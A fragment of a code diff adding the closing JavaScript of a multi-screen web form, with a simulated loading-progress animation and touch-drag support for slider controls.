+            const percentElement = document.getElementById('loadingPercent' + screenNum);
+
+            const interval = setInterval(() => {
+                progress += Math.random() * 15;
+                if (progress >= 100) {
+                    progress = 100;
+                    clearInterval(interval);
+                    setTimeout(() => {
+                        nextScreen();
+                    }, 1000);
+                }
+
+                fillElement.style.width = progress + '%';
+                percentElement.textContent = Math.round(progress) + '%';
+            }, 200);
+        }
+
+        // Touch support for sliders
+        document.addEventListener('touchstart', function (event) {
+            const target = event.target;
+            if (target.classList.contains('slider-thumb')) {
+                const type = target.closest('[id*="Slider"]').id.replace('Slider', '').replace('weight', 'age').replace('goal', 'urgency');
+                startDrag(event, type);
+            }
+        });
+
+        // Initialize progress
+        updateProgress();
+    </script>
+
+</body>
+
+</html>
